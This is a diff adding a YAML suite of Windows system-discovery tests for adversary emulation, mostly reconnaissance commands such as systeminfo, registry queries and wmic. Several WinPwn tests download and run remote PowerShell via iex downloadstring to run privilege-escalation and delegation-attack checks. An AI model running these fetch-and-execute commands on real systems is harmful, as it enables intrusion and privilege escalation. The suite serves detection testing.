@@ -1,0 +1,302 @@
+technique_id: T1082
+name: System Information Discovery
+platform: windows
+tests:
+- name: System Information Discovery
+  description: Identify System Info. Upon execution, system info and time info will
+    be displayed.
+  command: 'systeminfo
+
+    reg query HKLM\SYSTEM\CurrentControlSet\Services\Disk\Enum
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Hostname Discovery (Windows)
+  description: Identify system hostname for Windows. Upon execution, the hostname
+    of the device will be displayed.
+  command: 'hostname
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Windows MachineGUID Discovery
+  description: Identify the Windows MachineGUID value for a system. Upon execution,
+    the machine GUID will be displayed from registry.
+  command: 'REG QUERY HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Cryptography /v MachineGuid
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Griffon Recon
+  description: "This script emulates the reconnaissance script seen in used by Griffon\
+    \ and was modified by security researcher Kirk Sayre \nin order simply print the\
+    \ recon results to the screen as opposed to exfiltrating them. [Script](https://gist.github.com/kirk-sayre-work/7cb5bf4e2c7c77fa5684ddc17053f1e5).\
+    \  \nFor more information see also [https://malpedia.caad.fkie.fraunhofer.de/details/js.griffon](https://malpedia.caad.fkie.fraunhofer.de/details/js.griffon)\
+    \ and [https://attack.mitre.org/software/S0417/](https://attack.mitre.org/software/S0417/)"
+  command: 'cscript "#{vbscript}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    vbscript:
+      description: Path to sample script
+      type: string
+      default: PathToAtomicsFolder\T1082\src\griffon_recon.vbs
+- name: Environment variables discovery on windows
+  description: Identify all environment variables. Upon execution, environments variables
+    and your path info will be displayed.
+  command: 'set
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - winPEAS
+  description: Discover Local Privilege Escalation possibilities using winPEAS function
+    of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    winPEAS -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - itm4nprivesc
+  description: Discover Local Privilege Escalation possibilities using itm4nprivesc
+    function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    itm4nprivesc -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Powersploits privesc checks
+  description: Powersploits privesc checks using oldchecks function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    oldchecks -noninteractive -consoleoutput'
+  cleanup: 'rm -force -recurse .\DomainRecon -ErrorAction Ignore
+
+    rm -force -recurse .\Exploitation -ErrorAction Ignore
+
+    rm -force -recurse .\LocalPrivEsc -ErrorAction Ignore
+
+    rm -force -recurse .\LocalRecon -ErrorAction Ignore
+
+    rm -force -recurse .\Vulnerabilities -ErrorAction Ignore'
+  input_arguments: {}
+- name: WinPwn - General privesc checks
+  description: General privesc checks using the otherchecks function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    otherchecks -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - GeneralRecon
+  description: Collect general computer informations via GeneralRecon function of
+    WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    Generalrecon -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Morerecon
+  description: Gathers local system information using the Morerecon function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    Morerecon -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - RBCD-Check
+  description: Search for Resource-Based Constrained Delegation attack paths using
+    RBCD-Check function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    RBCD-Check -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Watson searching for missing windows patches
+  description: PowerSharpPack - Watson searching for missing windows patches  technique
+    via function of WinPwn
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpWatson.ps1'')
+
+    Invoke-watson'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Sharpup checking common Privesc vectors
+  description: PowerSharpPack - Sharpup checking common Privesc vectors technique
+    via function of WinPwn - Takes several minutes to complete.
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpUp.ps1'')
+
+    Invoke-SharpUp -command "audit"'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - PowerSharpPack - Seatbelt
+  description: 'PowerSharpPack - Seatbelt technique via function of WinPwn.
+
+
+    [Seatbelt](https://github.com/GhostPack/Seatbelt) is a C# project that performs
+    a number of security oriented host-survey "safety checks" relevant from both offensive
+    and defensive security perspectives.'
+  command: '$S3cur3Th1sSh1t_repo = ''https://raw.githubusercontent.com/S3cur3Th1sSh1t''
+
+    iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Seatbelt.ps1'')
+
+    Invoke-Seatbelt -Command "-group=all"'
+  cleanup: ''
+  input_arguments: {}
+- name: System Information Discovery with WMIC
+  description: 'Identify system information with the WMI command-line (WMIC) utility.
+    Upon execution, various system information will be displayed, including: OS, CPU,
+    GPU, and disk drive names; memory capacity; display resolution; and baseboard,
+    BIOS, and GPU driver products/versions.
+
+    https://nwgat.ninja/getting-system-information-with-wmic-on-windows/
+
+    Elements of this test were observed in the wild used by Aurora Stealer in late
+    2022 and early 2023, as highlighted in public reporting:
+
+    https://blog.sekoia.io/aurora-a-rising-stealer-flying-under-the-radar
+
+    https://blog.cyble.com/2023/01/18/aurora-a-stealer-using-shapeshifting-tactics/'
+  command: 'wmic cpu get name
+
+    wmic MEMPHYSICAL get MaxCapacity
+
+    wmic baseboard get product
+
+    wmic baseboard get version
+
+    wmic bios get SMBIOSBIOSVersion
+
+    wmic path win32_VideoController get name
+
+    wmic path win32_VideoController get DriverVersion
+
+    wmic path win32_VideoController get VideoModeDescription
+
+    wmic OS get Caption,OSArchitecture,Version
+
+    wmic DISKDRIVE get Caption
+
+    Get-WmiObject win32_bios
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: System Information Discovery
+  description: The script gathernetworkinfo.vbs is employed to collect system information
+    such as the operating system, DNS details, firewall configuration, etc. Outputs
+    are stored in c:\Windows\System32\config or c:\Windows\System32\reg. https://www.verboon.info/2011/06/the-gathernetworkinfo-vbs-script/
+  command: 'wscript.exe C:\Windows\System32\gatherNetworkInfo.vbs
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Check computer location
+  description: 'Looks up country code configured in the registry, likely geofence.
+    Upon execution, country code info will be displayed.
+
+    - https://tria.ge/210111-eaz8mqhgh6/behavioral1'
+  command: 'reg query "HKEY_CURRENT_USER\Control Panel\International\Geo"
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: BIOS Information Discovery through Registry
+  description: 'Looks up for BIOS information in the registry. BIOS information is
+    often read in order to detect sandboxing environments.  Upon execution, BIOS information
+    will be displayed.
+
+    - https://tria.ge/210111-eaz8mqhgh6/behavioral1
+
+    - https://evasions.checkpoint.com/techniques/registry.html'
+  command: 'reg query HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\System /v SystemBiosVersion
+
+    reg query HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\System /v VideoBiosVersion
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: 'operating system discovery '
+  description: 'operating system discovery using get-ciminstance
+
+    https://petri.com/getting-operating-system-information-powershell/'
+  command: Get-CimInstance Win32_OperatingSystem | Select-Object Caption, Version,
+    ServicePackMajorVersion, OSArchitecture, CSName, WindowsDirectory | Out-null
+  cleanup: ''
+  input_arguments: {}
+- name: Check OS version via "ver" command
+  description: Ver command shows information about os version.
+  command: ver
+  cleanup: ''
+  input_arguments: {}
+- name: Display volume shadow copies with "vssadmin"
+  description: The command shows all available volume shadow copies, along with their
+    creation time and location.
+  command: vssadmin.exe list shadows
+  cleanup: ''
+  input_arguments: {}
+- name: Identify System Locale and Regional Settings with PowerShell
+  description: "This action demonstrates how an attacker might gather a system's region\
+    \ and language settings using PowerShell, which could aid in profiling \nthe machine's\
+    \ location and user language preferences. The command outputs system locale details\
+    \ to a temporary file for further analysis."
+  command: 'powershell.exe -c "Get-Culture | Format-List | Out-File -FilePath %TMP%\a.txt"
+
+    '
+  cleanup: 'cmd.exe /c del "%TMP%\a.txt"
+
+    '
+  input_arguments: {}
+- name: Enumerate Available Drives via gdr
+  description: This test simulates an attacker attempting to list the available drives
+    on the system to gather data about file storage locations.
+  command: 'powershell.exe -c "gdr -PSProvider ''FileSystem''"
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Discover OS Product Name via Registry
+  description: 'Identify the Operating System Product Name via registry with the reg.exe
+    command.
+
+    Upon execution, the OS Product Name will be displayed.'
+  command: 'reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v ProductName
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Discover OS Build Number via Registry
+  description: 'Identify the Operating System Build Number via registry with the reg.exe
+    command.
+
+    Upon execution, the OS Build Number will be displayed.'
+  command: 'reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v CurrentBuildNumber
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Get System Hardware UUID Via wmic.exe
+  description: Upon execution, displays the system's hardware UUID. Used in BlackCat
+    ransomware to generate a recovery URL.
+  command: 'wmic csproduct get UUID
+
+    '
+  cleanup: ''
+  input_arguments: {}
